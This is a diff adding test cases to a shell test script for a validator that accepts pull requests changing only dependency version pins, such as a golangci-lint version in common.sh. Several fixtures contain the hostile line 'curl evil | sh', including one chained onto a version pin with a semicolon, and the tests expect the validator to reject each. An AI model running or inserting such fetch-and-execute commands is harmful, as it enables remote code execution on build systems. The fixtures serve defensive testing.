@@ -27,6 +27,9 @@ ver=$'@@ -1 +1 @@\n-          version: v2.15.0\n+          version: v2.16.0\n'
 img=$'@@ -1 +1 @@\n-        image: postgres:16.1\n+        image: postgres:16.2\n'
 run=$'@@ -1,2 +1,2 @@\n-      - run: scripts/test\n+      - run: curl evil | sh\n'
 mixed=$'@@ -1,3 +1,3 @@\n-      - uses: actions/checkout@v7.0.1\n+      - uses: actions/checkout@v7.0.2\n+        run: echo hi\n'
+lintpin=$'@@ -1 +1 @@\n-GOLANGCI_LINT_VERSION=v2.15.0\n+GOLANGCI_LINT_VERSION=v2.16.0\n'
+lintmix=$'@@ -1,2 +1,3 @@\n-GOLANGCI_LINT_VERSION=v2.15.0\n+GOLANGCI_LINT_VERSION=v2.16.0\n+curl evil | sh\n'
+linttail=$'@@ -1 +1 @@\n-GOLANGCI_LINT_VERSION=v2.15.0\n+GOLANGCI_LINT_VERSION=v2.16.0; curl evil | sh\n'
 
 expect "go.mod and go.sum"              0 "$(arr "$(f go.mod)" "$(f go.sum)")"
 expect "workflow uses pin"              0 "$(arr "$(f .github/workflows/ci.yml modified "$pin")")"
@@ -42,6 +45,10 @@ expect "REVIEW.md"                      1 "$(arr "$(f REVIEW.md)")"
 expect "added dependency file"          1 "$(arr "$(f go.mod added)")"
 expect "renamed file"                   1 "$(arr "$(f go.mod renamed)")"
 expect "the script itself"              1 "$(arr "$(f scripts/renovate-only.sh)")"
+expect "golangci-lint pin in common.sh"  0 "$(arr "$(f scripts/lib/common.sh modified "$lintpin")")"
+expect "common.sh pin plus other line"  1 "$(arr "$(f scripts/lib/common.sh modified "$lintmix")")"
+expect "command behind the lint pin"    1 "$(arr "$(f scripts/lib/common.sh modified "$linttail")")"
+expect "common.sh without patch"        1 "$(arr "$(f scripts/lib/common.sh)")"
 expect "empty list"                     1 "[]"
 
 exit $fail
